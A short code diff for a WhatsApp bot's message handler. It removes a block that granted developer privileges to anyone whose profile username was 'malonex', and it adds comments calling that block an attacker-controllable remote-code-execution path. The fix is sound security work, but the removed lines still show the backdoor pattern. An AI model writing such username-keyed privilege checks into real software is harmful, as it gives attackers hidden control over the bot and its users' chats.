@@ -698,13 +698,10 @@ export default async (client, m, chatUpdate, store) => {
         // never grant dev privileges to arbitrary senders, or mode restrictions
         // (private/group/inbox) become inert whenever the bot is paired on an owner
         // number. The bot itself stays privileged via _fromMe / itsMe below.
+        // isDev is a SENDER attribute resolved from OWNER_NUMBERS only.
+        // Never elevate based on a user-set WhatsApp profile username —
+        // usernames are attacker-controlled and this was an RCE path.
         let isDev = isDevNumber(m.sender);
-        if (!isDev) {
-            try {
-                const uname = getCachedUsername(m.sender) || m.senderUsername || null;
-                if (uname && String(uname).toLowerCase() === "malonex") isDev = true;
-            } catch {}
-        }
         if (_fromMe && !isDev) {
             try {
                 // bot account is always treated as privileged
